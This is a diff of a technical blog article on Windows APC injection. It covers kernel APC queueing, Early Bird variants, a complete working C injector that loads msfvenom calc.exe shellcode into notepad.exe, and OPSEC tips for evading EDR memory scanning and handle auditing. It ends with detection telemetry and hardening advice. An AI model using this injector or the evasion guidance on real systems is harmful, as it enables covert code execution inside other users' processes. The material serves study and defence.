@@ -1,6 +1,6 @@
 ---
-title: "APC Injection: Alertable Threads & QueueUserAPC Internals"
-description: "Imagine you have a worker (a thread) who is currently taking a nap (waiting state). You slip a note under their door (queue an APC) that says \"when you wake up..."
+title: "APC Injection: Alertable Threads, KAPC Internals & QueueUserAPC"
+description: "First-principles breakdown of Windows Asynchronous Procedure Calls (APCs), kernel-mode KAPC queueing, alertable wait states, classic vs Early Bird injection, a working C implementation, and EDR detection telemetry."
 pubDate: 2026-08-29
 category: "Windows Internals"
 difficulty: "intermediate"
@@ -11,215 +11,167 @@ series: "Windows Internals"
 part: 1
 ---
 
-## What is APC Injection — The Simple Explanation
+Asynchronous Procedure Calls (APCs) are a core Windows execution mechanism designed so threads can run queued callbacks asynchronously in their own context—most commonly to complete asynchronous I/O operations. Offensive tooling abuses this same mechanism to schedule shellcode on an existing thread inside another process instead of creating a brand-new thread with `CreateRemoteThread`.
 
-Imagine you have a **worker** (a thread) who is currently **taking a nap** (waiting state). You slip a **note under their door** (queue an APC) that says "when you wake up, do this task first." When the worker wakes up, they read the note and do your task before continuing their normal work.
-
-That is APC injection. You queue your shellcode as a task to an existing thread. When that thread wakes up from its wait — it executes your shellcode first.
+Understanding APC injection requires looking beyond the `QueueUserAPC` Win32 API and tracing how the Windows kernel stores, queues, and delivers APC objects across the user/kernel boundary.
 
 ---
 
-## Why APC Injection is Stealthier Than CreateRemoteThread
+## Why Attackers Prefer APC Injection Over `CreateRemoteThread`
+
+Classic remote thread injection allocates executable memory in a target process and calls `CreateRemoteThread` pointing at the payload. From a telemetry perspective, that leaves an obvious cross-process thread-creation event:
+
 ```text
 CreateRemoteThread:
-  → Creates a BRAND NEW thread
-  → Sysmon Event ID 8 fires
-  → Thread start address is your shellcode (suspicious)
-  → EDR sees: external process created thread in target
-  → Defender alert fires
+  [Injector] --CreateRemoteThread--> [Target Process]
+    ├─ Allocates RWX/RX memory in target
+    ├─ Spawns a BRAND NEW thread (Sysmon Event ID 8)
+    ├─ Thread Win32StartAddress points to unbacked memory
+    └─ Kernel callback PsSetCreateThreadNotifyRoutine fires
 
-APC Injection:
-  → No new thread created
-  → Uses an EXISTING thread
-  → That thread's start address still shows its legitimate location
-  → Your shellcode runs as if the thread just woke up normally
-  → Much harder to distinguish from legitimate behavior
+Classic APC Injection:
+  [Injector] --QueueUserAPC--------> [Existing Thread in Target]
+    ├─ Allocates memory in target (still observable)
+    ├─ Reuses an EXISTING thread (no new thread created)
+    ├─ Thread start address remains legitimate (e.g., ntdll!RtlUserThreadStart)
+    └─ Executes only when the thread enters an alertable wait state
 ```
+
+Reusing an existing thread does not make injection invisible—it shifts *which* detection invariants break. Modern EDRs still monitor cross-process memory allocation, memory protection changes, `QueueUserAPC`/`NtQueueApcThread` calls via ETW Threat Intelligence, and abnormal call stacks pointing into unbacked `MEM_PRIVATE` pages.
 
 ---
 
-## The Concept of Alertable Wait — Critical to Understand
+## Kernel Internals: How Windows Queues and Delivers APCs
 
-APC injection ONLY works if the target thread is in an **alertable wait state**. This means the thread called one of these functions with the alertable flag set to TRUE:
+Every Windows thread is represented in kernel mode by an `ETHREAD` structure, whose embedded `KTHREAD` contains a `KAPC_STATE` structure (`ApcState`). Inside `KAPC_STATE`, Windows maintains two doubly linked lists:
 
-```c
-SleepEx(milliseconds, TRUE);                    // ← TRUE = alertable
-WaitForSingleObjectEx(handle, time, TRUE);      // ← TRUE = alertable
-WaitForMultipleObjectsEx(count, handles, wait, time, TRUE);
-MsgWaitForMultipleObjectsEx(..., TRUE);
-SignalObjectAndWait(...);
+- **`ApcListHead[KernelMode]`** — kernel-mode APCs (special and normal), executed at `APC_LEVEL` or `PASSIVE_LEVEL` before returning control to user mode.
+- **`ApcListHead[UserMode]`** — user-mode APCs queued via `QueueUserAPC`, `NtQueueApcThread`, or asynchronous I/O completion.
 
-```
-
-
-> **Note:**
-> If a thread calls `Sleep(1000)` — NOT alertable. Your APC will sit in the queue forever.
-> If a thread calls `SleepEx(1000, TRUE)` — alertable. Your APC fires immediately when it starts sleeping.
-
----
-
-## Step-by-Step Logic — APC Injection
 ```text
-Step 1: FIND A TARGET PROCESS AND THREAD
-        Find a process with a thread in an alertable wait state
-        Get a handle to that process
-        Get a handle to that thread
-
-Step 2: WRITE YOUR SHELLCODE INTO TARGET PROCESS MEMORY
-        Allocate memory in the target process
-        Write your shellcode bytes into that memory
-        Make that memory executable
-
-Step 3: QUEUE YOUR SHELLCODE AS AN APC TO THAT THREAD
-        Call QueueUserAPC(shellcodeAddress, threadHandle, 0)
-        Your shellcode is now in the thread's APC queue
-        Nothing executes yet
-
-Step 4: WAIT FOR THE THREAD TO ENTER ALERTABLE WAIT
-        The thread continues whatever it was doing
-        Eventually it calls SleepEx() or WaitForSingleObjectEx() with TRUE
-        Windows checks the APC queue
-        Finds your APC
-        Executes your shellcode
-        Thread continues normally after
+KTHREAD
+  └─ KAPC_STATE (ApcState)
+       ├─ ApcListHead[KernelMode] ──> [KAPC] ──> [KAPC]
+       ├─ ApcListHead[UserMode]   ──> [KAPC] ──> [KAPC]
+       ├─ Process                 (owning KPROCESS)
+       ├─ KernelApcInProgress
+       ├─ KernelApcPending
+       └─ UserApcPending
 ```
 
----
+When user-mode code calls `QueueUserAPC`, the execution path crosses into the kernel:
 
-## Understanding Each Step Deeply
+1. `kernelbase!QueueUserAPC` validates arguments and invokes `ntdll!NtQueueApcThread`.
+2. `ntdll!NtQueueApcThread` transitions via `syscall` into `ntoskrnl!NtQueueApcThread`.
+3. The kernel allocates a `KAPC` object with `ExAllocatePool2`, initializes it with `KeInitializeApc` (setting the target `KTHREAD`, `UserMode` processor mode, and the caller's routine pointer), and inserts it into the target thread's `ApcListHead[UserMode]` via `KeInsertQueueApc`.
+4. Nothing executes yet. The kernel only marks `UserApcPending` when the target thread is actually in an **alertable wait state** (or when a special user-mode APC is explicitly requested).
+5. When the thread resumes from the wait and transitions back from kernel mode to user mode, `ntoskrnl!KiDeliverApc` pops the `KAPC`, transfers execution to `ntdll!KiUserApcDispatcher` in user mode, and invokes the queued callback.
 
----
+### Alertable Wait States
 
-### 🔷 Step 1 — Finding a Good Target Thread
-
-Not every thread works. You need a thread that:
-
-1. Is in a process you can open (have permissions)
-2. Will enter an alertable wait at some point
+Standard user-mode APCs **only** execute when the target thread explicitly enters an alertable wait by passing `TRUE` (`bAlertable`) to an extended wait API:
 
 ```c
-// Good targets for APC injection:
-// explorer.exe    — always has alertable threads
-// notepad.exe     — main thread uses alertable waits
-// Any process that does I/O or sleeps in loops
+SleepEx(milliseconds, TRUE);                                  // TRUE = alertable
+WaitForSingleObjectEx(handle, time, TRUE);                    // TRUE = alertable
+WaitForMultipleObjectsEx(count, handles, wait, time, TRUE);
+MsgWaitForMultipleObjectsEx(count, handles, time, mask, MWMO_ALERTABLE);
+SignalObjectAndWait(handleToSignal, handleToWaitOn, time, TRUE);
+```
 
-// Open the target process
+> **Note:** Calling `Sleep(1000)` is **not** alertable (`bAlertable = FALSE`). Any standard user-mode APC queued to that thread stays pending in `ApcListHead[UserMode]` until the thread either calls an alertable wait or exits.
+
+### Two Important Variants Beyond Classic APC
+
+1. **Early Bird APC Injection:** Spawns a legitimate process (e.g., `svchost.exe` or `notepad.exe`) in a `CREATE_SUSPENDED` state, writes shellcode into it, calls `QueueUserAPC` on the primary thread *before* its first user-mode instruction executes, and calls `ResumeThread`. Because `ntdll!LdrInitializeThunk` calls `NtTestAlert` during process initialization, the queued APC fires reliably without waiting for application behavior.
+2. **Special User-Mode APCs (`NtQueueApcThreadEx` / `QueueUserAPC2`):** Introduced in Windows 10 RS5+ (and exposed via `QueueUserAPC2` in newer Windows SDKs with `QUEUE_USER_APC_FLAGS_SPECIAL_USER_APC`), these bypass the alertable wait requirement by interrupting the thread on its next transition out of kernel mode.
+
+---
+
+## Step-by-Step Classic APC Injection Workflow
+
+```text
+Step 1: Enumerate target process & threads
+        Open process handle (PROCESS_VM_OPERATION | PROCESS_VM_WRITE)
+        Snapshot threads and open handles (THREAD_SET_CONTEXT)
+
+Step 2: Allocate & write payload
+        VirtualAllocEx() -> reserve & commit payload region
+        WriteProcessMemory() -> copy position-independent shellcode
+
+Step 3: Queue APC on candidate threads
+        QueueUserAPC((PAPCFUNC)remoteBuffer, hThread, 0)
+        Kernel inserts KAPC into each thread's ApcListHead[UserMode]
+
+Step 4: Wait for alertable execution
+        When any targeted thread enters an alertable wait,
+        KiDeliverApc -> ntdll!KiUserApcDispatcher runs the payload
+```
+
+### Step 1 — Opening the Process and Enumerating Threads
+
+In production tooling, request only the minimal access rights required rather than `PROCESS_ALL_ACCESS` and `THREAD_ALL_ACCESS`, because broad access masks are strong behavioral indicators in Sysmon Event ID 10 and kernel handle-audit callbacks (`ObRegisterCallbacks`):
+
+- Process rights: `PROCESS_VM_OPERATION | PROCESS_VM_WRITE`
+- Thread rights: `THREAD_SET_CONTEXT`
+
+```c
+// Open the target process (lab example uses PROCESS_ALL_ACCESS for brevity)
 HANDLE hProcess = OpenProcess(
     PROCESS_ALL_ACCESS,
     FALSE,
-    targetPID  // PID of your target
+    targetPID
 );
 
-// Get all threads of that process using a snapshot
-HANDLE hSnapshot = CreateToolhelp32Snapshot(
-    TH32CS_SNAPTHREAD,  // snapshot of all threads
-    0                    // 0 = all processes
-);
+// Snapshot all threads on the system (0 = all processes)
+HANDLE hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
 
 THREADENTRY32 te = { sizeof(te) };
-Thread32First(hSnapshot, &te);
-
-// Walk through all threads
-// Find ones belonging to our target process
-do {
-    if (te.th32OwnerProcessID == targetPID) {
-        // This thread belongs to our target process
-        // Open it
-        HANDLE hThread = OpenThread(
-            THREAD_ALL_ACCESS,
-            FALSE,
-            te.th32ThreadID
-        );
-        // Save this handle for Step 3
-    }
-} while (Thread32Next(hSnapshot, &te));
-```
-
----
-
-### 🔷 Step 2 — Writing Shellcode Into Target Process
-
-```c
-// Our shellcode — for demo: opens calculator
-// In real attack: this would be a reverse shell or C2 beacon
-unsigned char shellcode[] = {
-    // msfvenom -p windows/x64/exec CMD=calc.exe -f c
-    // (generate your own — placeholder here)
-    0x50, 0x51, 0x52, 0x53, ...
-};
-
-SIZE_T shellcodeSize = sizeof(shellcode);
-
-// Step 2a: Allocate memory in target process
-PVOID remoteBuffer = VirtualAllocEx(
-    hProcess,            // target process
-    NULL,                // let OS choose address
-    shellcodeSize,       // size of shellcode
-    MEM_COMMIT | MEM_RESERVE,
-    PAGE_EXECUTE_READWRITE  // must be executable
-);
-
-printf("[+] Allocated memory at: 0x%p\n", remoteBuffer);
-
-// Step 2b: Write shellcode into that memory
-WriteProcessMemory(
-    hProcess,
-    remoteBuffer,        // destination in target process
-    shellcode,           // our shellcode bytes
-    shellcodeSize,
-    NULL
-);
-
-printf("[+] Shellcode written to target process\n");
-```
-
----
-
-### 🔷 Step 3 — Queue the APC to Every Thread
-
-```c
-// Queue the APC to every thread we found
-// We queue to ALL threads because we don't know which one
-// will enter an alertable wait first
-
-for (each thread handle we collected) {
-    QueueUserAPC(
-        (PAPCFUNC)remoteBuffer,  // function to call = our shellcode address
-        hThread,                  // which thread to queue it to
-        NULL                      // argument to pass (we use NULL)
-    );
-    printf("[+] APC queued to thread: %d\n", threadId);
+if (Thread32First(hSnapshot, &te)) {
+    do {
+        if (te.th32OwnerProcessID == targetPID) {
+            HANDLE hThread = OpenThread(THREAD_SET_CONTEXT, FALSE, te.th32ThreadID);
+            // Save or queue APC on hThread
+        }
+    } while (Thread32Next(hSnapshot, &te));
 }
+CloseHandle(hSnapshot);
 ```
 
-> **Note:** `QueueUserAPC` takes a **function pointer** as the first argument. We cast our shellcode address to `PAPCFUNC`. When the thread wakes up from alertable wait, it calls this "function" — which is actually our shellcode.
+### Step 2 — Allocating and Writing Shellcode
 
----
+`VirtualAllocEx` reserves and commits virtual memory inside the target process's address space, and `WriteProcessMemory` copies the payload bytes into that buffer.
 
-### 🔷 Step 4 — Waiting for Execution
+> **OPSEC:** Allocating `PAGE_EXECUTE_READWRITE` (`RWX`) immediately creates a high-confidence anomaly for memory scanners (such as Moneta or Hunt-Sleeping-Beacons). A cleaner sequence allocates `PAGE_READWRITE`, writes the payload, and flips permissions to `PAGE_EXECUTE_READ` with `VirtualProtectEx` before queueing the APC.
+
+### Step 3 — Queueing the APC
 
 ```c
-// Nothing else needed from us.
-// The thread will execute our APC the next time it:
-//   - calls SleepEx(x, TRUE)
-//   - calls WaitForSingleObjectEx(h, x, TRUE)
-//   - calls any other alertable wait function
-
-// We just wait and our shellcode will run
-printf("[+] APC queued. Waiting for thread to enter alertable wait...\n");
-Sleep(5000);  // give it time
+QueueUserAPC(
+    (PAPCFUNC)remoteBuffer,  // Cast payload address to APC callback pointer
+    hThread,                 // Handle with THREAD_SET_CONTEXT
+    0                        // Optional ULONG_PTR parameter passed to callback
+);
 ```
+
+In classic injection against a running GUI process, operators queue the APC across multiple threads because user mode cannot directly guarantee which thread will enter an alertable wait first. This carries a stability risk: if *more than one* thread enters an alertable wait, the payload may execute multiple times unless guarded by synchronization or run via Early Bird against a single suspended thread.
 
 ---
 
-## The Complete Working Code — APC Injection
+## Complete Working Lab Code (x64 C)
+
+The following complete lab implementation targets a running `notepad.exe` process inside an isolated Windows VM using a standard `calc.exe` demonstration payload generated with:
+
+```bash
+msfvenom -p windows/x64/exec CMD=calc.exe -f c
+```
 
 ```c
 #include <Windows.h>
 #include <TlHelp32.h>
 #include <stdio.h>
 
-// Shellcode that opens calc.exe
+// Demo payload: spawns calc.exe
 // Generated with: msfvenom -p windows/x64/exec CMD=calc.exe -f c
 unsigned char shellcode[] = {
     0xfc, 0x48, 0x83, 0xe4, 0xf0, 0xe8, 0xc0, 0x00,
@@ -259,51 +211,40 @@ unsigned char shellcode[] = {
     0x65, 0x78, 0x65, 0x00
 };
 
-// Function to find PID by process name
 DWORD FindProcessId(const char* processName) {
     HANDLE hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
     PROCESSENTRY32 pe = { sizeof(pe) };
-    
-    Process32First(hSnapshot, &pe);
-    do {
-        if (_stricmp(pe.szExeFile, processName) == 0) {
-            CloseHandle(hSnapshot);
-            return pe.th32ProcessID;
-        }
-    } while (Process32Next(hSnapshot, &pe));
-    
+
+    if (Process32First(hSnapshot, &pe)) {
+        do {
+            if (_stricmp(pe.szExeFile, processName) == 0) {
+                CloseHandle(hSnapshot);
+                return pe.th32ProcessID;
+            }
+        } while (Process32Next(hSnapshot, &pe));
+    }
+
     CloseHandle(hSnapshot);
     return 0;
 }
 
-int main() {
-    // ── STEP 1: Find target process ──
-    // We target notepad.exe — open it first before running this
+int main(void) {
     const char* targetName = "notepad.exe";
     DWORD targetPID = FindProcessId(targetName);
-    
+
     if (targetPID == 0) {
         printf("[-] Could not find %s — open it first!\n", targetName);
         return 1;
     }
-    
-    printf("[+] Found %s — PID: %d\n", targetName, targetPID);
-    
-    // ── STEP 2: Open the target process ──
-    HANDLE hProcess = OpenProcess(
-        PROCESS_ALL_ACCESS,
-        FALSE,
-        targetPID
-    );
-    
+
+    printf("[+] Found %s — PID: %lu\n", targetName, targetPID);
+
+    HANDLE hProcess = OpenProcess(PROCESS_ALL_ACCESS, FALSE, targetPID);
     if (!hProcess) {
-        printf("[-] OpenProcess failed: %d\n", GetLastError());
+        printf("[-] OpenProcess failed: %lu\n", GetLastError());
         return 1;
     }
-    
-    printf("[+] Opened process handle\n");
-    
-    // ── STEP 3: Allocate and write shellcode ──
+
     PVOID remoteBuffer = VirtualAllocEx(
         hProcess,
         NULL,
@@ -311,111 +252,112 @@ int main() {
         MEM_COMMIT | MEM_RESERVE,
         PAGE_EXECUTE_READWRITE
     );
-    
+    if (!remoteBuffer) {
+        printf("[-] VirtualAllocEx failed: %lu\n", GetLastError());
+        CloseHandle(hProcess);
+        return 1;
+    }
+
     printf("[+] Allocated memory at: 0x%p\n", remoteBuffer);
-    
-    WriteProcessMemory(
-        hProcess,
-        remoteBuffer,
-        shellcode,
-        sizeof(shellcode),
-        NULL
-    );
-    
-    printf("[+] Shellcode written\n");
-    
-    // ── STEP 4: Get all threads and queue APC ──
+
+    if (!WriteProcessMemory(hProcess, remoteBuffer, shellcode, sizeof(shellcode), NULL)) {
+        printf("[-] WriteProcessMemory failed: %lu\n", GetLastError());
+        CloseHandle(hProcess);
+        return 1;
+    }
+
     HANDLE hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
     THREADENTRY32 te = { sizeof(te) };
-    
     int apcCount = 0;
-    Thread32First(hSnapshot, &te);
-    
-    do {
-        if (te.th32OwnerProcessID == targetPID) {
-            HANDLE hThread = OpenThread(
-                THREAD_ALL_ACCESS,
-                FALSE,
-                te.th32ThreadID
-            );
-            
-            if (hThread) {
-                QueueUserAPC(
-                    (PAPCFUNC)remoteBuffer,
-                    hThread,
-                    NULL
-                );
-                printf("[+] APC queued to thread TID: %d\n",
-                    te.th32ThreadID);
-                apcCount++;
-                CloseHandle(hThread);
+
+    if (Thread32First(hSnapshot, &te)) {
+        do {
+            if (te.th32OwnerProcessID == targetPID) {
+                HANDLE hThread = OpenThread(THREAD_ALL_ACCESS, FALSE, te.th32ThreadID);
+                if (hThread) {
+                    if (QueueUserAPC((PAPCFUNC)remoteBuffer, hThread, 0)) {
+                        printf("[+] APC queued to TID: %lu\n", te.th32ThreadID);
+                        apcCount++;
+                    }
+                    CloseHandle(hThread);
+                }
             }
-        }
-    } while (Thread32Next(hSnapshot, &te));
-    
+        } while (Thread32Next(hSnapshot, &te));
+    }
+
     CloseHandle(hSnapshot);
-    
     printf("[+] Total APCs queued: %d\n", apcCount);
-    printf("[+] Click inside Notepad or interact with it\n");
-    printf("[+] This forces its thread into an alertable state\n");
-    printf("[+] Shellcode will execute — watch for calc.exe\n");
-    
-    // Wait and watch
+    printf("[+] Interact with Notepad to trigger an alertable wait state.\n");
+
     Sleep(10000);
-    
     CloseHandle(hProcess);
     return 0;
 }
 ```
 
----
-
-## How to Build and Run — APC Injection
-```text
-Step 1: Open Visual Studio 2022
-Step 2: New Project → Console App (C++)
-Step 3: Name it: APCInjection
-Step 4: Paste the code above
-Step 5: Properties → Platform = x64
-Step 6: Build → Build Solution
-
-BEFORE RUNNING:
-  1. Open Notepad (this is your target)
-  2. Open Process Explorer (to watch what happens)
-  3. Open Process Monitor (filter: process name = notepad.exe)
-
-Step 7: Run APCInjection.exe AS ADMINISTRATOR
-Step 8: Click inside Notepad / interact with it
-        This triggers the thread's alertable wait
-        calc.exe should pop up
-```
+> **Note:** On modern Windows 11, `notepad.exe` is a packaged store app with multiple helper threads and may spawn tabs in child processes. If classic APC queueing does not trigger immediately, interact with File → Open or test against a simple custom target loop calling `SleepEx(1000, TRUE)` in the lab.
 
 ---
 
-## What to Watch in Process Explorer During Both Attacks
+## Building and Observing in a Lab VM
 
-### During Process Hollowing:
 ```text
-1. Watch for notepad.exe appearing as SUSPENDED
-   → Properties → Threads tab → Thread count = 1, State = Suspended
+1. Visual Studio 2022 -> New Project -> Console App (C++) -> APCInjection
+2. Paste the code above and set Platform = x64
+3. Build -> Build Solution
 
-2. After resume → Memory Map tab on notepad.exe
-   → You will see calc.exe sections instead of notepad sections
+Before running:
+  - Launch notepad.exe (target)
+  - Launch Process Explorer / Process Hacker 2 (inspect memory & threads)
+  - Launch Process Monitor (filter: Process Name is notepad.exe)
 
-3. Strings tab on that process
-   → Strings from calc.exe — not notepad
+4. Run APCInjection.exe inside the isolated Windows VM
+5. Interact with Notepad to trigger an alertable wait and observe calc.exe
 ```
 
-### During APC Injection:
+### What to Observe in Process Explorer
+
 ```text
-1. notepad.exe → Memory Map tab
-   → Look for a RWX region with no module name
-   → That is your shellcode sitting in memory
+During APC Injection:
+  1. notepad.exe -> Memory tab
+     Look for a private RWX region (MEM_PRIVATE) with no backing module name.
+  2. notepad.exe -> Handles tab
+     No new file handles on disk for the payload itself.
+  3. Process tree after execution
+     calc.exe spawns as a child process of notepad.exe because Notepad's
+     own thread executed the queued APC callback.
 
-2. notepad.exe → Handles tab
-   → No new file handles (shellcode is in memory only)
-
-3. Process tree after shellcode runs
-   → calc.exe appears as child of notepad.exe
-   → Because notepad's thread created the calc process
+Comparison with Process Hollowing:
+  1. Process Hollowing creates notepad.exe SUSPENDED (1 thread, Suspended state).
+  2. After resume, the process image region is replaced/unbacked at ImageBase.
+  3. Memory strings reflect the injected PE instead of Notepad.
 ```
+
+---
+
+## Detection, Telemetry & Mitigations
+
+Even though APC injection avoids `Sysmon Event ID 8` (`CreateRemoteThread`), defenders have multiple reliable detection layers:
+
+| Telemetry Source | Signal / Artifact | Caveat |
+|---|---|---|
+| **ETW (`Microsoft-Windows-Threat-Intelligence`)** | `KERNEL_THREATINT_KEYWORD_QUEUEUSERAPC_REMOTE` captures remote `NtQueueApcThread` calls directly from the kernel | Requires PPL-protected consumer (EDR/Defender) |
+| **Sysmon Event ID 10** | Cross-process `OpenProcess` with `PROCESS_VM_OPERATION \| PROCESS_VM_WRITE` | High volume unless filtered by target & access mask |
+| **Memory Scanning** | Executable `MEM_PRIVATE` region without a backing file on disk | Must distinguish JIT runtimes (browsers, .NET) |
+| **Call Stack Analysis** | Return address in `KiUserApcDispatcher` transferring into unbacked memory | Strong low-FP signal when combined with ETW |
+| **Child Process Anomalies** | Unexpected child processes (e.g., `notepad.exe -> cmd.exe / calc.exe`) | Detects post-execution fallout rather than injection itself |
+
+**Defensive hardening:**
+- Enable **Control Flow Guard (CFG)** and **Arbitrary Code Guard (ACG)** where supported to block dynamic creation/execution of unsigned private code pages.
+- Use **Attack Surface Reduction (ASR)** rules and modern EDR sensors subscribed to `Microsoft-Windows-Threat-Intelligence`.
+- Alert on cross-process `THREAD_SET_CONTEXT` handle requests targeting LOLBins or system services.
+
+---
+
+## References
+
+- Microsoft Learn — [`QueueUserAPC` function (`processthreadsapi.h`)](https://learn.microsoft.com/en-us/windows/win32/api/processthreadsapi/nf-processthreadsapi-queueuserapc)
+- Microsoft Learn — [Asynchronous Procedure Calls (Win32 documentation)](https://learn.microsoft.com/en-us/windows/win32/sync/asynchronous-procedure-calls)
+- Microsoft Learn — [`NtQueueApcThread` / `QueueUserAPC2` (`processthreadsapi.h`)](https://learn.microsoft.com/en-us/windows/win32/api/processthreadsapi/nf-processthreadsapi-queueuserapc2)
+- MITRE ATT&CK — [T1055.004: Process Injection — Asynchronous Procedure Call](https://attack.mitre.org/techniques/T1055/004/)
+- Pavel Yosifovich, Alex Ionescu, Mark Russinovich, David Solomon — *Windows Internals, Part 1* (7th Edition), Chapter 4 (Threads & APCs)
